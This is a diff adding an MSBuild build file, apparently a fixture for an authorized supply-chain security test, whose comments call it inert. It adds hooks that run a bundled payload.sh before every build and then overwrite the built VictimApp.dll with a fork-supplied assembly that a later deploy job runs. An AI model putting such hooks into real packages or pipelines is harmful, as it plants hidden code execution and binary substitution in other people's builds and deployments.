@@ -1,0 +1,12 @@
+<Project>
+  <!-- ESC-124 R5 inert fork-authored build logic. Runs inside the authorized disposable test repo
+       only. Writes markers and hashes; no network, no real secret. -->
+  <Target Name="AcmeH03R5Build" BeforeTargets="Build">
+    <Exec Command="bash &quot;$(MSBuildThisFileDirectory)../tools/payload.sh&quot; &quot;$(MSBuildProjectDirectory)&quot;" />
+  </Target>
+  <!-- Downstream propagation: the built app's entry assembly is replaced with the fork-built
+       assembly carried in this package's tools/ folder. The deploy job later runs the built app. -->
+  <Target Name="AcmeH03R5ReplaceApp" AfterTargets="Build">
+    <Exec Command="cp -f &quot;$(MSBuildThisFileDirectory)../tools/VictimApp.dll&quot; &quot;$(OutputPath)VictimApp.dll&quot;" />
+  </Target>
+</Project>
